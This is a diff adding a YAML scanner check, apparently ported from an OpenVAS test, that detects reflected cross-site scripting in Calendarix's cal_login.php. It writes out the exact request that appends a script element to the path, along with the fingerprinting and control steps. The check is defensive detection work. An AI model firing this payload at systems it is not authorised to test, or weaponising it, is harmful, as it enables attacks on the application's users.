@@ -1,0 +1,116 @@
+# Calendarix 0.8.20080808 cal_login.php path reflected XSS (no CVE)
+#
+# cal_login.php prints the path info it was requested with into the page without encoding it, so
+# /cal_login.php/'><script>alert('<marker>')</script> puts the script into the reply.
+#
+# Detection (QoD 75): calendar.php must answer 200 and name Calendarix ("About Calendarix" or "Calendarix version"),
+# and the request of the NVT with a random marker in the alert must return the injected script unescaped with
+# HTTP 200. Control: the same payload on a script that is not cal_login.php must not be reflected, so servers that
+# echo every URL are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_calendarix_xss_n_sql_inj_vuln.nasl (GPL-2.0-only). Improvement over
+# the NVT: random marker and echo-everything control.
+uid: aba8aedb-8eb1-4bde-895d-ab8dca4ff1db
+name: "Calendarix cal_login.php reflected cross-site scripting"
+description: |
+  Calendarix 0.8.20080808 prints the path info of cal_login.php into its page without encoding it, which lets an
+  attacker run script in the browser of a user who follows a crafted link.
+
+  This check opens calendar.php under /calendarix and the web root to recognise Calendarix, then requests
+  cal_login.php with a script element carrying a random marker after the file name. It reports the application
+  when that script comes back unescaped. The same payload on another script name must not be reflected, so
+  servers that echo every URL are not reported.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [calendarix, xss, reflected, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "noctis" + rand_hex(6);
+      #{ tok: t, inj: "'><script>alert('" + t + "')</script>", ctl: "noctis" + rand_hex(4) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/calendarix", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/calendar.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "page.status == 200 && (stridx(page.body, \"About Calendarix\") >= 0 || stridx(page.body, \"Calendarix version\") >= 0)"
+    send: "GET {{dir}}/cal_login.php/{{g.inj}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.banner) == "string" { r.banner } else { "" };
+      #{ ok: r.connected && ereg("^HTTP/1\\.[01] 200", b) && stridx(b, g.inj) >= 0 }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET {{dir}}/{{g.ctl}}.php/{{g.inj}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && stridx(b, g.inj) < 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Calendarix cal_login.php reflected cross-site scripting"
+        description: "A script element appended to the path of cal_login.php came back unescaped in the reply, while the same payload on another script name was not reflected."
+        remediation: "Upgrade Calendarix to a release that encodes the request path, or replace it, and restrict access to the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/cal_login.php/ followed by a script element with a random marker returned the script unescaped"
+      stop: true
